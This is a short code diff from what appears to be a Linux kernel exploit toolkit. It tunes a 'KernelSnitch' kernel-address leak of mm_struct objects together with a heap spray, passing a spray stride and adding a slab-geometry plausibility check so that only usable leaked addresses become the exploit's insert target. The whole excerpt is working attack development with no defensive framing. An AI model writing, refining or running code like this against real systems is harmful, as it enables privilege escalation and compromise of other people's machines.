@@ -1110,7 +1110,8 @@ namespace ghostlock::support {
          * hide the mm from the leak. */
         kernelsnitch::KernelSnitchOwner snitch = kernelsnitch::KernelSnitchOwner::create(
             kernelsnitch::SCAN_PRIMARY_INNER, 0, static_cast<size_t>(cpu_count),
-            ghostlock::profile::kernelsnitch_collisions(), 0,
+            ghostlock::profile::kernelsnitch_collisions(),
+            static_cast<size_t>(spray_stride), 0,
             static_cast<size_t>(config::runtime_config_snapshot().main_cpu));
         /* The forked leak child borrows the shared mmap context through this
          * compatibility alias; the owner remains the only releaser. */
@@ -1218,6 +1219,21 @@ namespace ghostlock::support {
             leaked < kernel::KERNELSNITCH_IDENTITY_START ||
             leaked >= kernel::g_direct_map_end) {
             pr_warning("KernelSnitch mm_struct leak failed\n");
+            snitch.reset();
+            for (size_t i = 0; i < prepare_ctx.childs.size(); i++) {
+                kill_child(prepare_ctx.childs[i]);
+            }
+            cleanup_page_prepare_state();
+            return 0;
+        }
+
+        /* Fail closed on a structurally impossible leak: the slab-order vote
+         * only reorders on a failed candidate. An address that cannot be an
+         * mm object under any supported slab order must never become the
+         * insert target; a retryable prepare failure is the safe outcome. */
+        if (!kernelsnitch::slab_candidate_plausible(leaked, spray_stride)) {
+            pr_warning("[spray] leaked address fails the slab geometry; refusing "
+                       "the run\n");
             snitch.reset();
             for (size_t i = 0; i < prepare_ctx.childs.size(); i++) {
                 kill_child(prepare_ctx.childs[i]);
